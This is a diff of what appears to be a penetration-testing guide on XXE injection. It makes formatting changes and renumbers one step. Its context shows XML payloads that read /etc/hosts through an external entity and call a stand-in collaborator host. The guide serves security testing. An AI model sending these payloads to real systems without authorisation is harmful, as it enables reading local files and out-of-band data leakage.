@@ -23,6 +23,7 @@ Applications accepting archive-based custom file formats (ZIP, JAR, WAR, APK) co
 Test local file entities before remote (HTTP/FTP). Outbound network connections often blocked; local XXE works even when remote fails.
 
 1. Test non-system entity:
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE title [<!ENTITY test "hello">]>
@@ -33,6 +34,7 @@ Test local file entities before remote (HTTP/FTP). Outbound network connections 
 ```
 
 2. Test local file read:
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE title [<!ENTITY xxe SYSTEM 'file:///etc/hosts'>]>
@@ -42,7 +44,7 @@ Test local file entities before remote (HTTP/FTP). Outbound network connections 
 </packageinfo>
 ```
 
-3. Test remote entity (expect to fail if egress filtered — not conclusive):
+1. Test remote entity (expect to fail if egress filtered — not conclusive):
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE title [<!ENTITY xxe SYSTEM 'https://collaborator.example.com/xxe'>]>
